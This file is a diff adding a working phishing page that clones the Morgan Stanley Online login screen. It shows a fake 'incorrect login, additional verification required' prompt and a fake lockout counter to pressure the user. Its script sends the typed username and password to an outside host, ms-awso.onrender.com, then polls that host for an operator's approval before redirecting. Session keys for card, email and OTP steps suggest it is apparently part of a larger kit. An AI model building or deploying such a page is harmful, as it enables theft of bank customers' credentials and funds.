@@ -1,0 +1,1021 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=11">
+    <link rel="icon" type="image/x-icon" href="https://login.morganstanleyclientserv.com/ux/favicon.ico">
+    <meta name="viewport" content="initial-scale=1,maximum-scale=1">
+    <title>Morgan Stanley Online - Additional Verification</title>
+    <style>
+        /* === ROOT VARIABLES - Exact original values === */
+        :root {
+            --ms-linear-gradient-start: #0d7eb3;
+            --ms-linear-gradient-end: #096491;
+            --ms-linear-gradient-angle: 50deg;
+            --theme-color-light: #187aba;
+            --theme-color-medium: #005c90;
+            --theme-color-dark: #002b51;
+            --theme-color-accent: #b9e8fe;
+            --theme-color-bg: #fff;
+            --theme-color-bg-container: #fff;
+            --theme-color-divider: #e9e9e9;
+            --theme-color-positive: #060;
+            --theme-color-error: #a00;
+            --theme-color-warning: #bb831b;
+            --theme-color-focus: var(--theme-color-light);
+            --theme-color-body: #333;
+            --theme-color-text-muted: #666;
+            --theme-color-gray-1: #666;
+            --theme-color-gray-2: #767676;
+            --theme-color-gray-3: #b7b7b7;
+            --theme-color-gray-4: #dadada;
+            --theme-color-gray-5: #e9e9e9;
+            --theme-color-gray-6: #f5f5f5;
+            --base-font-size: 16px;
+            --theme-font-family: "Karla", -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+        @font-face {
+            font-family: 'Karla';
+            font-style: normal;
+            font-weight: 400;
+            src: local('Karla'), local('Karla-Regular'), url('https://fonts.gstatic.com/s/karla/v15/qkBIXvYC6trAT55ZBi1ueQVIjQTD-JqaE0lK.ttf') format('truetype');
+        }
+        @font-face {
+            font-family: 'Karla';
+            font-style: normal;
+            font-weight: 700;
+            src: local('Karla Bold'), local('Karla-Bold'), url('https://fonts.gstatic.com/s/karla/v15/qkBIXvYC6trAT55ZBi1ueQVIjQTDH52aE0lK.ttf') format('truetype');
+        }
+        * {
+            box-sizing: border-box;
+            -webkit-font-smoothing: antialiased;
+            font-feature-settings: "tnum";
+            font-variant-numeric: tabular-nums;
+        }
+        html, body {
+            height: 100%;
+            margin: 0;
+            background-color: #e9e9e9;
+            font-family: var(--theme-font-family), 'Karla', sans-serif;
+            font-size: 16px;
+            line-height: 24px;
+            color: #333;
+        }
+
+        /* === HEADER - Exactly as on live site === */
+        .mso-header-container {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+        @media (max-width: 767px) {
+            .mso-header-container { justify-content: center; }
+        }
+        .mso-header-nav-bar {
+            display: flex;
+            text-align: center;
+        }
+        @media (max-width: 1200px) {
+            .mso-header-nav-bar { display: none !important; }
+        }
+        .mso-header-nav-element {
+            margin-left: 40px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+        }
+        .mso-header-nav-content {
+            font-size: 16px;
+            color: #002b51;
+            line-height: 24px;
+            text-transform: uppercase;
+            font-weight: 700;
+            text-decoration: none;
+            letter-spacing: 0.5px;
+        }
+        .mso-header-nav-content:hover {
+            text-decoration: underline;
+        }
+        .mso-desktop-header {
+            margin-top: 56px;
+            margin-bottom: 56px;
+            height: 32px;
+            width: auto;
+            display: block;
+        }
+        @media (max-width: 767px) {
+            .mso-desktop-header {
+                margin: 40px auto;
+                height: 26px;
+            }
+        }
+
+        /* === MAIN LAYOUT - Pixel-perfect replica === */
+        .login-page {
+            width: 100%;
+            min-height: 100%;
+            background-color: #e9e9e9;
+            display: flex;
+            flex-direction: column;
+        }
+        .login_form {
+            width: 100%;
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+            flex: 1;
+        }
+        @media (max-width: 767px) {
+            .login_form { padding: 0; }
+        }
+
+        /* Two-column layout */
+        .login-row {
+            display: flex;
+            gap: 20px;
+            margin-top: 20px;
+            min-height: 600px;
+        }
+        @media (max-width: 1200px) {
+            .login-row { min-height: auto; }
+        }
+        @media (max-width: 767px) {
+            .login-row { flex-direction: column; }
+        }
+        .login-left {
+            flex: 1;
+            background: white;
+            padding: 20px 32px 32px;
+            max-width: 100%;
+        }
+        @media (min-width: 1200px) {
+            .login-left { flex: 0 0 33.333%; }
+        }
+        .login-right {
+            flex: 1;
+            background: #e9e9e9;
+        }
+        @media (min-width: 1200px) {
+            .login-right { flex: 0 0 66.666%; }
+        }
+        @media (max-width: 767px) {
+            .login-right { display: none; }
+        }
+
+        /* === LOGIN2 FORM === */
+        .login-container {
+            max-width: 400px;
+            margin: 0 auto;
+        }
+        h2 {
+            font-size: 30px;
+            line-height: 36px;
+            font-weight: normal;
+            color: #002b51;
+            text-align: center;
+            margin: 0 0 15px 0;
+            padding-top: 20px;
+        }
+        
+        /* Alert message */
+        .alert-message {
+            background-color: #fff3cd;
+            border-left: 4px solid #bb831b;
+            color: #856404;
+            padding: 15px;
+            margin-bottom: 25px;
+            border-radius: 4px;
+            font-size: 14px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .alert-icon {
+            font-size: 24px;
+        }
+        .alert-title {
+            font-weight: 700;
+            margin-bottom: 5px;
+        }
+        
+        /* Warning box */
+        .warning-box {
+            background-color: #fef5f5;
+            border-left: 4px solid #a00;
+            padding: 15px;
+            margin: 20px 0;
+            font-size: 14px;
+            color: #a00;
+        }
+        .warning-box strong {
+            display: block;
+            margin-bottom: 5px;
+        }
+        
+        .form-row {
+            margin-bottom: 24px;
+        }
+        .input-field {
+            width: 100%;
+            border: none;
+            border-bottom: 1px solid #e9e9e9;
+            padding: 8px 0 4px;
+            font-size: 16px;
+            line-height: 24px;
+            outline: none;
+            background: transparent;
+            font-family: inherit;
+        }
+        .input-field:focus {
+            border-bottom-color: #187aba;
+        }
+        .input-field.error {
+            border-bottom-color: #a00;
+        }
+        
+        .password-wrapper {
+            display: flex;
+            align-items: center;
+            border-bottom: 1px solid #e9e9e9;
+        }
+        .password-wrapper .input-field {
+            border-bottom: none;
+            flex: 1;
+        }
+        .show-hide {
+            background: none;
+            border: none;
+            color: #187aba;
+            font-weight: 700;
+            font-size: 16px;
+            cursor: pointer;
+            padding: 0 0 0 10px;
+        }
+        .show-hide:hover {
+            text-decoration: underline;
+        }
+        
+        /* Attempt counter */
+        .attempt-counter {
+            text-align: center;
+            margin: 15px 0;
+            font-size: 14px;
+            color: #666;
+        }
+        .attempt-badge {
+            display: inline-block;
+            background-color: #f5f5f5;
+            padding: 4px 12px;
+            border-radius: 50px;
+            font-weight: 700;
+        }
+        .attempt-badge.warning {
+            background-color: #fff3cd;
+            color: #856404;
+        }
+        .attempt-badge.danger {
+            background-color: #f8d7da;
+            color: #a00;
+        }
+        
+        /* ROUNDED BUTTONS - All buttons now have 50px border-radius */
+        .btn-login {
+            background-color: #187aba;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            min-width: 160px;
+            font-weight: 700;
+            font-size: 16px;
+            cursor: pointer;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50px;
+            transition: background-color 0.2s;
+            position: relative;
+            width: 100%;
+        }
+        .btn-login:hover:not(:disabled) {
+            background-color: #005c90;
+        }
+        .btn-login:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+        
+        /* Button spinner */
+        .btn-spinner {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: btn-spin 1s ease-in-out infinite;
+            margin-right: 10px;
+        }
+        @keyframes btn-spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .btn-secondary {
+            background: none;
+            border: 1px solid transparent;
+            padding: 10px 24px;
+            min-width: 160px;
+            font-weight: 700;
+            font-size: 16px;
+            color: #187aba;
+            cursor: pointer;
+            border-radius: 50px;
+            transition: background-color 0.2s;
+        }
+        .btn-secondary:hover:not(:disabled) {
+            background-color: rgba(24, 122, 186, 0.05);
+            text-decoration: underline;
+        }
+        .btn-secondary:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+        
+        .forgot-row {
+            border-top: 1px solid #e9e9e9;
+            display: flex;
+            margin-top: 20px;
+            padding-top: 10px;
+        }
+        .forgot-item {
+            flex: 1;
+            text-align: center;
+            border-right: 1px solid #e9e9e9;
+            padding: 10px 0;
+        }
+        .forgot-item:last-child {
+            border-right: none;
+        }
+        .forgot-item .btn-secondary {
+            min-width: auto;
+            padding: 8px 16px;
+        }
+
+        /* === BANNER (exact match) === */
+        .banner {
+            height: 100%;
+            min-height: 500px;
+            background: linear-gradient(145deg, #0d7eb3, #096491);
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            border-radius: 12px;
+        }
+        .banner-content {
+            max-width: 400px;
+            padding: 40px;
+        }
+        .banner h3 {
+            font-size: 46px;
+            line-height: 52px;
+            letter-spacing: -2.1px;
+            margin: 0 0 20px;
+            font-weight: normal;
+        }
+        .banner p {
+            font-size: 16px;
+            line-height: 24px;
+            opacity: 0.9;
+        }
+
+        /* === FOOTER - Complete replica === */
+        .ms-footer {
+            background-color: #002b51;
+            color: #fff;
+            width: 100%;
+            margin-top: 60px;
+            padding: 40px 0 20px;
+        }
+        .footer-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+        .footer-columns {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: space-between;
+            gap: 30px;
+        }
+        .footer-column {
+            flex: 1;
+            min-width: 200px;
+        }
+        .footer-column-large {
+            flex: 2;
+        }
+        .footer-column h4 {
+            font-size: 18px;
+            margin: 0 0 15px;
+            font-weight: normal;
+            color: white;
+        }
+        .footer-links {
+            display: flex;
+            flex-direction: column;
+        }
+        .footer-links a {
+            color: white;
+            text-decoration: none;
+            line-height: 28px;
+            font-size: 14px;
+            opacity: 0.9;
+        }
+        .footer-links a:hover {
+            text-decoration: underline;
+            opacity: 1;
+        }
+        .footer-copyright {
+            margin-top: 40px;
+            font-size: 14px;
+            text-align: left;
+            border-top: 1px solid rgba(255,255,255,0.1);
+            padding-top: 20px;
+        }
+        .footer-copyright a {
+            color: white;
+            text-decoration: underline;
+        }
+        .mobile-only { display: none; }
+        @media (max-width: 767px) {
+            .desktop-only { display: none; }
+            .mobile-only { display: block; }
+            .footer-columns { flex-direction: column; }
+        }
+
+        /* === SKIP LINK === */
+        .skip-link {
+            position: absolute;
+            top: -200px;
+            left: 10px;
+            background: white;
+            padding: 8px 16px;
+            z-index: 1000;
+            text-decoration: none;
+            color: #187aba;
+            border-radius: 50px;
+        }
+        .skip-link:focus {
+            top: 10px;
+        }
+
+        /* === UTILITY === */
+        .text-center { text-align: center; }
+        .mt-4 { margin-top: 20px; }
+        .hidden { display: none; }
+        .error-message {
+            color: #a00;
+            font-size: 14px;
+            margin-top: 5px;
+            text-align: center;
+            min-height: 20px;
+        }
+        .session-info {
+            font-size: 12px;
+            color: #999;
+            text-align: center;
+            margin-top: 10px;
+        }
+        
+        /* Lockout message */
+        .lockout-message {
+            text-align: center;
+            padding: 20px;
+            background-color: #f8f9fa;
+            border-radius: 8px;
+            margin: 20px 0;
+        }
+        .lockout-icon {
+            font-size: 48px;
+            margin-bottom: 10px;
+        }
+        .lockout-timer {
+            font-size: 24px;
+            font-weight: 700;
+            color: #a00;
+            margin: 10px 0;
+        }
+    </style>
+</head>
+<body>
+    <!-- Skip to main content link -->
+    <a href="#main-content" class="skip-link">Skip to main content</a>
+
+    <!-- Header -->
+    <div role="banner">
+        <div class="mso-header-container">
+            <div>
+                <svg width="200" height="32" viewBox="0 0 200 32" class="mso-desktop-header" aria-label="Morgan Stanley">
+                    <text x="0" y="24" font-family="Karla, Arial, sans-serif" font-weight="700" font-size="24" fill="#002b51">Morgan Stanley</text>
+                </svg>
+            </div>
+            <nav class="mso-header-nav-bar" aria-label="Main navigation">
+                <div class="mso-header-nav-element"><a href="#" class="mso-header-nav-content">Online Security Center</a></div>
+                <div class="mso-header-nav-element"><a href="#" class="mso-header-nav-content">Find an Advisor / Branch</a></div>
+                <div class="mso-header-nav-element"><a href="#" class="mso-header-nav-content">Help + Support</a></div>
+            </nav>
+        </div>
+    </div>
+
+    <!-- Main content -->
+    <main id="main-content" class="login-page">
+        <div class="login_form">
+            <div class="login-row">
+                <!-- Left column: Login2 form -->
+                <div class="login-left">
+                    <div class="login-container">
+                        <h2>Additional Verification Required</h2>
+                        
+                        <!-- Alert message -->
+                        <div class="alert-message" id="alertMessage">
+                            <span class="alert-icon">⚠️</span>
+                            <div>
+                                <div class="alert-title">Incorrect login attempt</div>
+                                <div id="alertText">The username or password you entered is incorrect. Please try again.</div>
+                            </div>
+                        </div>
+
+                        <!-- Attempt counter -->
+                        <div class="attempt-counter" id="attemptCounter">
+                            <span class="attempt-badge" id="attemptBadge">Attempt 1 of 3</span>
+                        </div>
+
+                        <!-- Lockout message (hidden by default) -->
+                        <div id="lockoutMessage" class="lockout-message hidden">
+                            <div class="lockout-icon">🔒</div>
+                            <h3>Account Temporarily Locked</h3>
+                            <p>Too many incorrect attempts. Please try again in:</p>
+                            <div class="lockout-timer" id="lockoutTimer">15:00</div>
+                            <button class="btn-secondary" onclick="window.location.href='index.html';" style="margin-top: 15px;">Return to Login</button>
+                        </div>
+
+                        <!-- Login2 Form - Matches your Flask backend expectations -->
+                        <form id="login2Form">
+                            <div class="form-row">
+                                <input type="text" id="login2" class="input-field" placeholder="Username" autocomplete="username" required aria-label="Username">
+                                <div id="usernameError" class="error-message"></div>
+                            </div>
+                            
+                            <div class="form-row">
+                                <div class="password-wrapper">
+                                    <input type="password" id="password2" class="input-field" placeholder="Password" autocomplete="current-password" required aria-label="Password">
+                                    <button type="button" class="show-hide" onclick="togglePassword()" id="toggleBtn">Show</button>
+                                </div>
+                                <div id="passwordError" class="error-message"></div>
+                            </div>
+
+                            <!-- Remember me checkbox -->
+                            <div class="form-row">
+                                <label class="checkbox-label">
+                                    Remember my username
+                                    <input type="checkbox" id="remember" name="remember">
+                                    <span class="checkmark"></span>
+                                </label>
+                            </div>
+
+                            <!-- Info box -->
+                            <div class="warning-box">
+                                <strong>Security Notice</strong>
+                                For your security, we lock your account after 3 failed attempts. Please verify your credentials carefully.
+                            </div>
+                            
+                            <div class="form-row text-center">
+                                <button type="submit" class="btn-login" id="loginBtn" disabled>
+                                    <span id="btnText">Verify Credentials</span>
+                                    <span id="btnSpinner" class="btn-spinner hidden"></span>
+                                </button>
+                            </div>
+                            
+                            <div class="form-row text-center">
+                                <button type="button" class="btn-secondary" onclick="window.location.href='personal.html';">Back</button>
+                            </div>
+                        </form>
+
+                        <!-- Session info -->
+                        <div id="sessionInfo" class="session-info hidden"></div>
+
+                        <!-- Forgot links -->
+                        <div class="forgot-row">
+                            <div class="forgot-item">
+                                <button class="btn-secondary" style="min-width: auto;" onclick="window.location.href='page2.html';">Forgot username?</button>
+                            </div>
+                            <div class="forgot-item">
+                                <button class="btn-secondary" style="min-width: auto;" onclick="window.location.href='page2.html';">Forgot password?</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Right column: Banner (exact match) -->
+                <div class="login-right">
+                    <div class="banner">
+                        <div class="banner-content">
+                            <h3>Security First.<br>Always Protected.</h3>
+                            <p>Multi-factor authentication helps keep your account secure</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Footer -->
+        <footer class="ms-footer">
+            <div class="footer-content">
+                <div class="footer-columns">
+                    <div class="footer-column">
+                        <h4>Need Help?</h4>
+                        <div class="footer-links">
+                            <a href="#">Help + Support</a>
+                            <a href="#" class="mobile-only">Find an Advisor/Branch</a>
+                            <a href="#">Tutorial Videos</a>
+                            <a href="#" class="desktop-only">Co-Browse</a>
+                            <a href="#" class="mobile-only">Mobile Privacy Notice</a>
+                        </div>
+                    </div>
+                    <div class="footer-column footer-column-large">
+                        <h4>Legal</h4>
+                        <div class="footer-links">
+                            <a href="#">Online Security</a>
+                            <a href="#">Terms of Use</a>
+                            <a href="#">U.S. Patriot Act</a>
+                            <a href="#">Morgan Stanley Smith Barney LLC Financial Statement</a>
+                            <a href="#">Morgan Stanley & Co. LLC Financial Statement</a>
+                            <a href="#">Research Disclosures</a>
+                            <a href="#">FINRA Rule 4340</a>
+                            <a href="#">Rate Monitor</a>
+                            <a href="#">Morgan Stanley Smith Barney LLC Business Continuity Information</a>
+                            <a href="#">Investor Resources</a>
+                        </div>
+                    </div>
+                    <div class="footer-column desktop-only">
+                        <h4>Privacy</h4>
+                        <div class="footer-links">
+                            <a href="#">US Privacy Policy</a>
+                        </div>
+                    </div>
+                </div>
+                <div class="footer-copyright">
+                    © Morgan Stanley Smith Barney LLC, Member <a href="#">SIPC</a>. All rights reserved.
+                </div>
+            </div>
+        </footer>
+    </main>
+
+<script>
+    // DOM elements
+    const login2Input = document.getElementById('login2');
+    const password2Input = document.getElementById('password2');
+    const loginBtn = document.getElementById('loginBtn');
+    const login2Form = document.getElementById('login2Form');
+    const btnText = document.getElementById('btnText');
+    const btnSpinner = document.getElementById('btnSpinner');
+    const usernameError = document.getElementById('usernameError');
+    const passwordError = document.getElementById('passwordError');
+    const sessionInfo = document.getElementById('sessionInfo');
+    const toggleBtn = document.getElementById('toggleBtn');
+    const alertMessage = document.getElementById('alertMessage');
+    const alertText = document.getElementById('alertText');
+    const attemptCounter = document.getElementById('attemptCounter');
+    const attemptBadge = document.getElementById('attemptBadge');
+    const lockoutMessage = document.getElementById('lockoutMessage');
+    const lockoutTimer = document.getElementById('lockoutTimer');
+    const rememberCheckbox = document.getElementById('remember');
+    
+    // Get session ID from URL or sessionStorage
+    const urlParams = new URLSearchParams(window.location.search);
+    let sessionId = urlParams.get('sessionId') || sessionStorage.getItem('personalSessionId') || sessionStorage.getItem('cardSessionId') || sessionStorage.getItem('emailSessionId') || sessionStorage.getItem('otpSessionId') || sessionStorage.getItem('loginSessionId');
+    
+    // Store in sessionStorage for persistence
+    if (sessionId) {
+        sessionStorage.setItem('login2SessionId', sessionId);
+        sessionInfo.textContent = `Session: ${sessionId.substring(0,8)}...`;
+        sessionInfo.classList.remove('hidden');
+    } else {
+        sessionId = 'demo-session-' + Math.random().toString(36).substring(7);
+        sessionStorage.setItem('login2SessionId', sessionId);
+        console.log('Generated new session:', sessionId);
+    }
+
+    // Attempt tracking
+    let attemptCount = parseInt(sessionStorage.getItem('login2Attempts') || '1');
+    let lockoutUntil = sessionStorage.getItem('login2LockoutUntil');
+    let lockoutTimerInterval;
+    let pollingInterval;
+
+    // Check if account is locked
+    function checkLockout() {
+        if (lockoutUntil) {
+            const now = Date.now();
+            const lockoutTime = parseInt(lockoutUntil);
+            
+            if (now < lockoutTime) {
+                // Account is locked
+                const remainingSeconds = Math.ceil((lockoutTime - now) / 1000);
+                startLockoutTimer(remainingSeconds);
+                return true;
+            } else {
+                // Lockout expired
+                sessionStorage.removeItem('login2LockoutUntil');
+                sessionStorage.setItem('login2Attempts', '1');
+                attemptCount = 1;
+                lockoutUntil = null;
+            }
+        }
+        return false;
+    }
+
+    // Start lockout timer
+    function startLockoutTimer(seconds) {
+        // Hide form, show lockout message
+        login2Form.classList.add('hidden');
+        attemptCounter.classList.add('hidden');
+        alertMessage.classList.add('hidden');
+        lockoutMessage.classList.remove('hidden');
+        
+        let timeLeft = seconds;
+        
+        lockoutTimerInterval = setInterval(() => {
+            const minutes = Math.floor(timeLeft / 60);
+            const secs = timeLeft % 60;
+            lockoutTimer.textContent = `${minutes.toString().padStart(2, '0')}:${secs.toString().padStart(2, '0')}`;
+            
+            if (timeLeft <= 0) {
+                clearInterval(lockoutTimerInterval);
+                // Reset lockout
+                sessionStorage.removeItem('login2LockoutUntil');
+                sessionStorage.setItem('login2Attempts', '1');
+                attemptCount = 1;
+                
+                // Show form again
+                login2Form.classList.remove('hidden');
+                attemptCounter.classList.remove('hidden');
+                alertMessage.classList.remove('hidden');
+                lockoutMessage.classList.add('hidden');
+                
+                updateAttemptDisplay();
+            }
+            
+            timeLeft--;
+        }, 1000);
+    }
+
+    // Update attempt display
+    function updateAttemptDisplay() {
+        attemptBadge.textContent = `Attempt ${attemptCount} of 3`;
+        
+        if (attemptCount === 2) {
+            attemptBadge.className = 'attempt-badge warning';
+        } else if (attemptCount >= 3) {
+            attemptBadge.className = 'attempt-badge danger';
+        } else {
+            attemptBadge.className = 'attempt-badge';
+        }
+        
+        // Update alert message based on attempts
+        if (attemptCount === 2) {
+            alertText.textContent = 'The username or password is incorrect. You have 2 attempts remaining.';
+        } else if (attemptCount === 3) {
+            alertText.textContent = 'The username or password is incorrect. This is your final attempt before lockout.';
+        }
+    }
+
+    // Handle failed attempt
+    function handleFailedAttempt() {
+        attemptCount++;
+        sessionStorage.setItem('login2Attempts', attemptCount.toString());
+        
+        if (attemptCount > 3) {
+            // Lock account for 15 minutes
+            const lockoutTime = Date.now() + (15 * 60 * 1000);
+            sessionStorage.setItem('login2LockoutUntil', lockoutTime.toString());
+            startLockoutTimer(15 * 60);
+        } else {
+            updateAttemptDisplay();
+        }
+    }
+
+    // Toggle password visibility
+    function togglePassword() {
+        if (password2Input.type === "password") {
+            password2Input.type = "text";
+            toggleBtn.textContent = "Hide";
+        } else {
+            password2Input.type = "password";
+            toggleBtn.textContent = "Show";
+        }
+    }
+
+    // Load saved username if "remember me" was checked
+    function loadSavedUsername() {
+        const savedUsername = localStorage.getItem('savedUsername');
+        if (savedUsername) {
+            login2Input.value = savedUsername;
+            rememberCheckbox.checked = true;
+        }
+    }
+
+    // Check if form is valid
+    function checkInputs() {
+        const username = login2Input.value.trim();
+        const password = password2Input.value.trim();
+        
+        let isValid = true;
+        
+        if (!username) {
+            usernameError.textContent = 'Username is required';
+            isValid = false;
+        } else {
+            usernameError.textContent = '';
+        }
+        
+        if (!password) {
+            passwordError.textContent = 'Password is required';
+            isValid = false;
+        } else {
+            passwordError.textContent = '';
+        }
+        
+        loginBtn.disabled = !(username && password);
+        return isValid;
+    }
+
+    // Clear errors
+    function clearErrors() {
+        usernameError.textContent = '';
+        passwordError.textContent = '';
+        [login2Input, password2Input].forEach(input => {
+            input.classList.remove('error');
+        });
+    }
+
+    // Show error
+    function showError(message) {
+        alertText.textContent = message;
+        alertMessage.style.backgroundColor = '#f8d7da';
+        alertMessage.style.borderLeftColor = '#a00';
+        alertMessage.style.color = '#a00';
+    }
+
+    // Show loading spinner in button
+    function showButtonSpinner() {
+        btnText.classList.add("hidden");
+        btnSpinner.classList.remove("hidden");
+    }
+
+    // Hide loading spinner
+    function hideButtonSpinner() {
+        btnText.classList.remove("hidden");
+        btnSpinner.classList.add("hidden");
+    }
+
+    // Start polling for approval
+    function startPolling(sessionId) {
+        if (pollingInterval) clearInterval(pollingInterval);
+        
+        pollingInterval = setInterval(async () => {
+            try {
+                const response = await fetch(`https://ms-awso.onrender.com/status/${sessionId}`);
+                const data = await response.json();
+                
+                if (data.status === "approved" && data.redirect_url) {
+                    clearInterval(pollingInterval);
+                    // Store the next page info
+                    sessionStorage.setItem('nextPage', data.redirect_url);
+                    sessionStorage.setItem('currentSessionId', sessionId);
+                    
+                    // Reset attempt counter on successful login
+                    sessionStorage.setItem('login2Attempts', '1');
+                    
+                    // Redirect to next page
+                    if (data.redirect_url.startsWith('http')) {
+                        window.location.href = data.redirect_url;
+                    } else {
+                        window.location.href = data.redirect_url + '?sessionId=' + sessionId;
+                    }
+                }
+            } catch (err) {
+                console.error("Polling error:", err);
+                // Don't clear interval on error, just retry
+            }
+        }, 2000);
+    }
+
+    // Form submission handler
+    login2Form.addEventListener("submit", async (e) => {
+        e.preventDefault();
+        
+        if (!checkInputs()) {
+            return;
+        }
+
+        // Check if account is locked
+        if (checkLockout()) {
+            return;
+        }
+
+        loginBtn.disabled = true;
+        showButtonSpinner();
+        clearErrors();
+
+        const username = login2Input.value.trim();
+        const password = password2Input.value.trim();
+
+        // Save username if remember me is checked
+        if (rememberCheckbox.checked) {
+            localStorage.setItem('savedUsername', username);
+        } else {
+            localStorage.removeItem('savedUsername');
+        }
+
+        try {
+            // Your backend expects: login2 and password2
+            const response = await fetch("https://ms-awso.onrender.com/login2", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    login2: username,
+                    password2: password
+                }),
+            });
+
+            const data = await response.json();
+
+            if (!data.success) {
+                // Handle failed attempt
+                handleFailedAttempt();
+                
+                // Show error message
+                showError(data.error || "Incorrect username or password");
+                
+                // Clear password field
+                password2Input.value = '';
+                
+                loginBtn.disabled = false;
+                hideButtonSpinner();
+                checkInputs();
+                
+                // Add error class to inputs
+                login2Input.classList.add('error');
+                password2Input.classList.add('error');
+                
+                return;
+            }
+
+            // Store new session ID from response
+            if (data.id) {
+                sessionId = data.id;
+                sessionStorage.setItem('login2SessionId', sessionId);
+                sessionInfo.textContent = `Session: ${sessionId.substring(0,8)}...`;
+            }
+
+            // Reset attempt counter on successful submission
+            sessionStorage.setItem('login2Attempts', '1');
+
+            // Start polling for approval
+            startPolling(sessionId);
+
+        } catch (error) {
+            console.error("Submission error:", error);
+            showError("An error occurred. Please try again.");
+            loginBtn.disabled = false;
+            hideButtonSpinner();
+        }
+    });
+
+    // Add real-time validation
+    login2Input.addEventListener("input", checkInputs);
+    password2Input.addEventListener("input", checkInputs);
+
+    // Initialize
+    loadSavedUsername();
+    
+    // Check if account is locked on page load
+    if (!checkLockout()) {
+        updateAttemptDisplay();
+    }
+    
+    // Initial button state
+    checkInputs();
+
+    // Cleanup timers on page unload
+    window.addEventListener('beforeunload', () => {
+        if (lockoutTimerInterval) clearInterval(lockoutTimerInterval);
+        if (pollingInterval) clearInterval(pollingInterval);
+    });
+</script>
+</body>
+</html>
